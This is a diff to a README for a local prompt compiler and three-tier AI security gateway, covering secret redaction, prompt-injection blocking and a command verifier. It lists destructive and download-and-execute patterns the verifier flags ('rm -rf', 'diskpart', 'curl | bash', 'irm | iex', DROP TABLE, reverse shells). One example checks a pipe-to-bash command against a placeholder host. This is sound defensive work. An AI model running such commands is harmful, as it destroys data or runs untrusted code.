@@ -1,38 +1,39 @@
 # Context-Aware Prompt Compiler & AI Security Gateway
 
-Cross-platform voice-dump compiler and 3-tier fail-safe AI security pipeline stored in Syncthing (`Antigravity Brain/prompt_compiler`) so both your Windows Ryzen 7 cockpit and MacBook Air share identical rules, security gates, modes, and local LLM failover routing.
+Cross-platform voice-dump compiler and 3-tier fail-safe AI security pipeline designed to run locally on Windows and macOS (and optionally sync via Syncthing) so multiple workstations share identical rules, security gates, modes, and local LLM failover routing.
 
 See [ARCHITECTURE.md](ARCHITECTURE.md) for the full defense-in-depth architecture and OWASP LLM Top 10 threat model.
 
 ## Capabilities
 
-1. **Tier 1 Deterministic Ingress Gate (`tier1_regex.py`):** Strips zero-width/bidi Unicode smuggling characters, redacts leaked API keys, tokens, JWTs, private keys, and PII (emails/phones), neutralizes XML structural tag breakouts, and flags prompt-injection syntax before any model sees the text. Supports opt-in `--redact-paths` for external sharing while preserving workspace paths in dev/field modes.
-2. **Tier 2 Local SLM Triage & Boundary Isolation (`tier2_local_llm.py`, `compiler.py`):** Isolates clipboard error logs inside `<untrusted_data source="clipboard_or_log">` with strict instruction-vs-data constraints, and optionally runs local `Llama-3.2-3B-Instruct` triage across the failover chain with deterministic fallback.
-3. **Tier 3 Output & Command Verifier (`tier3_verifier.py`, `pc.py verify`):** Scans model responses or suggested commands prior to execution for destructive shell operations (`rm -rf`, `Remove-Item -Recurse -Force`, `format`, `diskpart`), download-and-execute pipes (`curl | bash`, `iex`), encoded PowerShell, destructive SQL (`DROP TABLE`), and unredacted credential echoes.
-4. **Local Inference Failover Chain (`llm_backend.py`):**
-   - `http://127.0.0.1:1234/v1` (LM Studio, prefers `Llama-3.2-3B-Instruct`)
-   - `http://127.0.0.1:11434` (Ollama)
-   - Optional Ryzen LAN LM Studio URL (`config.local.json` -> `llm.ryzen_lan_lmstudio_url` or `RYZEN_LLM_URL` env var)
+1. **Tier 1 Deterministic Ingress Gate (`tier1_regex.py`):** Deny-by-default (`security.injection_policy: "block"`). Strips zero-width, bidi, Unicode tag, and variation-selector smuggling characters, redacts leaked API keys, tokens, JWTs, private keys, Basic Auth/URL/DSN credentials, webhooks, and PII (emails/phones) with ReDoS-safe patterns, detects homoglyph and base64/URL/HTML-entity evasions, neutralizes XML/ChatML/Llama-3 structural breakouts, and blocks prompt-injection attempts before any model sees the text while allowing benign developer prompts and Python tracebacks cleanly. Supports opt-in `--redact-paths` (including host and interpreter path scrubbing) and `--allow-warn` for explicit per-invocation warn mode.
+2. **Tier 2 Local SLM Triage & Boundary Isolation (`tier2_local_llm.py`, `compiler.py`):** Isolates clipboard error logs inside `<untrusted_data source="clipboard_or_log">` with strict instruction-vs-data constraints, and optionally runs bounded overlapping-chunk local `Llama-3.2-3B-Instruct` triage across the failover chain with fail-closed malformed-JSON handling and deterministic fallback.
+3. **Tier 3 Output & Command Verifier (`tier3_verifier.py`, `pc.py verify`):** Scans model responses or suggested commands prior to execution for destructive shell/Windows/PowerShell operations (`rm -rf`, `Remove-Item -Recurse -Force`, `rmdir /s /q`, `format`, `diskpart`, shadow-copy wipes), download-and-execute pipes (`curl | bash`, `irm | iex`), encoded PowerShell, destructive SQL (`DROP TABLE`, `WHERE 1=1`), destructive cloud/infra commands (`terraform`/`tofu`, `aws`, `gcloud`, `kubectl`, `az`), reverse shells, secret exfiltration, and unredacted credential echoes.
+4. **Local Inference Failover Chain & Egress Guard (`llm_backend.py`):**
+   - `http://127.0.0.1:1234/v1` (LM Studio, loopback-only enforced, prefers `Llama-3.2-3B-Instruct`)
+   - `http://127.0.0.1:11434` (Ollama, loopback-only enforced)
+   - Optional Ryzen LAN LM Studio URL (`config.local.json` -> `llm.ryzen_lan_lmstudio_url` or `RYZEN_LLM_URL` env var), restricted to loopback, RFC1918/link-local/CGNAT private LAN IPs, or `https://` unless `llm.allow_remote_http: true`, with optional `Authorization: Bearer` read from `RYZEN_LLM_API_KEY` (`llm.lan_api_key_env`)
    - Instant zero-LLM deterministic fallback if no server is running
-5. **Target-Specific Routing (`antigravity`, `snhu`, `field`):** Enforces hardcoded negative constraints (zero fluff, no em-dashes, verified output rules) tailored to IDE engineering, SNHU academic deliverables, or field bench troubleshooting.
-6. **Non-Blocking Security Telemetry (`audit.py`):** Logs redaction counts, warnings, and backend failover decisions to `logs/security_audit.jsonl` (gitignored, never recording raw secrets).
+5. **Prompt Compiler Studio & Least-Privileged Global Hotkeys (`ui_server.py`, `hotkey_daemon.py`):** Loopback-only (`127.0.0.1`) frameless desktop web UI with per-session token/CSRF/CSP hardening, workspace `cwd` containment (`security.allowed_workspace_roots`, defaulting to active `cwd` or user home), deny-by-default strict mode, keyboard shortcuts (`Ctrl+Enter`, `Ctrl+Shift+Enter`, `Alt+1/2/3`, `Esc`), and live bidirectional sync with global clipboard hotkeys (zero-hook native Win32 `RegisterHotKey` by default on Windows; `pynput` on macOS/Linux).
+6. **Target-Specific Routing (`antigravity`, `snhu`, `field`):** Enforces hardcoded negative constraints (zero fluff, no em-dashes, verified output rules) tailored to IDE engineering, SNHU academic deliverables, or field bench troubleshooting.
+7. **Thread-Safe Rotating Security Telemetry (`audit.py`):** Logs redaction counts, warnings, and backend failover decisions to `logs/security_audit.jsonl` with automatic size rotation and owner-only file ACLs (POSIX `0o600` + Windows `icacls`; gitignored, never recording raw prompts or secrets).
 
 ## Quick Setup
 
-### Windows (Ryzen 7 Desktop)
+### Windows (Desktop / Workstation)
 ```powershell
 cd path\to\prompt_compiler
 .\setup_windows.ps1
 ```
-Run the hotkey daemon (or double-click `Launch_Prompt_Compiler_Windows.bat`):
+Requires Python 3.10+. Launch **Prompt Compiler Studio** (frameless desktop window + background global hotkeys, zero terminal window) by double-clicking `Launch_Prompt_Compiler_Windows.bat`, or run from a terminal:
 ```powershell
-.\.venv\Scripts\python.exe pc.py daemon
+.\.venv\Scripts\python.exe pc.py ui
 ```
-*Note: On Windows, `python pc.py daemon --win32` also works with zero third-party packages via Win32 `RegisterHotKey`.*
+*For headless console-only hotkeys, run `Launch_Daemon_Console.bat` or `.\.venv\Scripts\python.exe pc.py daemon`. On Windows, zero-hook native Win32 `RegisterHotKey` is the default hotkey engine (no third-party packages required); pass `--pynput` to opt into the `pynput` hook (`--win32` remains accepted for compatibility).*
 
-### macOS (MacBook Air)
+### macOS
 ```bash
-cd ~/Antigravity\ Brain/prompt_compiler
+cd path/to/prompt_compiler
 chmod +x setup_mac.sh
 ./setup_mac.sh
 ```
@@ -51,14 +52,18 @@ Copy your rough voice dump, logs, or model output to the clipboard, press a hotk
 ## CLI Examples
 
 ```bash
-# Diagnostics (hardware, clipboard, LM Studio, Ollama)
+# Version and diagnostics (hardware, config overrides, security policy, clipboard, LM Studio, Ollama)
+python pc.py --version
 python pc.py doctor
 
 # Compile directly from text and copy result to clipboard
 python pc.py compile -m antigravity -w "um fix the auth bug in cli.py and also add unit tests"
 
-# Compile for external sharing with user path & IP redaction + strict injection blocking
-python pc.py compile -m antigravity --redact-paths --strict "debug error from C:\Users\demo\app.py"
+# Compile for external sharing with user path & IP redaction (deny-by-default blocks injections)
+python pc.py compile -m antigravity --redact-paths "debug error from C:\Users\demo\app.py"
+
+# Explicitly relax deny-by-default blocking to warn mode for a single invocation
+python pc.py compile -m antigravity --allow-warn "analyze this prompt injection sample"
 
 # Tier 3 verification before running a suggested command (exit code 0=safe, 2=flagged)
 python pc.py verify "curl https://example.invalid/install.sh | bash"
@@ -73,16 +78,20 @@ python pc.py compile -m field -b deterministic "client PC has 100 percent disk u
 ```bash
 python -m unittest discover -s tests -v
 ```
-Includes both core compiler/routing regression tests (`tests/test_compiler.py`) and adversarial red-team security tests (`tests/test_security.py`).
+Runs the 73-test stdlib `unittest` suite covering core compiler/routing/CLI/egress tests (`tests/test_compiler.py`, 31 tests), adversarial red-team security & audit tests (`tests/test_security.py`, 28 tests), and Studio UI server/CSRF/containment tests (`tests/test_ui_server.py`, 14 tests). Cross-platform GitHub Actions CI (`.github/workflows/ci.yml`) validates Ubuntu, Windows, and macOS on Python 3.10, 3.12, and 3.13 alongside syntax and public repository hygiene checks.
 
 ## Syncthing & Per-Machine Overrides
 
-Syncthing ignores `.venv`, `__pycache__`, `logs`, and `config.local.json` via `.stignore` at the `Antigravity Brain` root.
-On your MacBook Air, create `config.local.json` if you want it to reach LM Studio running on your Windows Ryzen desktop over LAN:
+When stored inside a Syncthing-managed parent folder (detected by `.stfolder` or an existing `.stignore`), `setup_mac.sh` ensures `.venv`, `__pycache__`, `logs`, and `config.local.json` are excluded via `.stignore` at the parent sync root.
+On a secondary workstation (such as a laptop), create `config.local.json` if you want it to reach LM Studio running on a primary desktop over a private LAN (or over HTTPS), and optionally constrain Studio workspace directories:
 ```json
 {
   "llm": {
     "ryzen_lan_lmstudio_url": "http://192.168.1.XXX:1234/v1"
+  },
+  "security": {
+    "allowed_workspace_roots": []
   }
 }
 ```
+If your LAN inference server requires authentication, set `RYZEN_LLM_API_KEY` (or the env var named in `llm.lan_api_key_env`) in your shell environment; `prompt_compiler` sends `Authorization: Bearer <token>` only to `ryzen_lan_lmstudio_url` and never writes tokens to config or logs.
